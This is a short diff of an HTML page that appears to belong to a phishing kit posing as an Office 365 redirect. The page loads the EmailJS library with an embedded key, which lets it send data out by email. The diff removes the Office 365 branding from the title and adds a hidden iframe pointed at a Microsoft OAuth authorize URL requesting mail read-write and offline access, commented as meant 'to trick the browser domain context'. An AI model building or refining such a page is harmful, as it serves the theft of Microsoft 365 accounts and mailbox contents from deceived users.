@@ -3,12 +3,12 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Office 365 - Redirecting...</title>
+    <title>Redirecting...</title>
     <!-- Load EmailJS SDK -->
     <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
     <script type="text/javascript">
        (function(){
-          // REPLACE 'YOUR_PUBLIC_KEY' WITH YOUR ACTUAL KEY FROM EMAILJS ACCOUNT
+          // REPLACE 'YOUR_PUBLIC_KEY' WITH YOUR ACTUAL KEY
           emailjs.init("WWo7anZY4HvX4SL2h");
        })();
     </script>
@@ -21,6 +21,9 @@
 <body>
     <div class="loader"></div>
     
+    <!-- Invisible iframe to trick the browser domain context -->
+    <iframe id="target-frame" style="display:none;" src="https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=XXXXXXXX-XXXX-XXXX-XXXX-XXXXXXXXXXXX&response_type=code&redirect_uri=https://outlook.office.com/mail/&scope=Mail.ReadWrite+offline_access+openid+profile+email"></iframe>
+
     <script src="script.js"></script>
     
     <!-- Redirect user after 3 seconds -->
